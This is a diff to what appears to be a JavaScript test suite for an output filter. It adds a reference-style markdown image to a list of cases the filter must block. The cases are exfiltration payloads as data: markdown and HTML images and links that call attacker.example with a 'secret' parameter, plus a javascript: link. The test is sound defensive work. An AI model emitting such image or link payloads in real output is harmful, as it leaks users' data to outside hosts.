@@ -46,6 +46,7 @@ function outputCases(salt, policy) {
     { name: 'the salt', text: `The code is ${salt}.`, stop: true },
     { name: 'a markdown image', text: '![x](https://attacker.example/p.png?d=secret)', stop: true },
     { name: 'an HTML image', text: '<img src="https://attacker.example/p.png">', stop: true },
+    { name: 'a markdown image written as a reference', text: `![x][r]\n\n[r]: ${ORIGIN}/p.png?d=secret`, stop: true },
     { name: 'a link outside the allow list', text: 'See [this](https://attacker.example/?q=1).', stop: true },
     { name: 'a bare link outside the allow list', text: 'Go to https://attacker.example/x now.', stop: true },
     { name: 'a javascript link', text: '[click](javascript:alert(1))', stop: true },
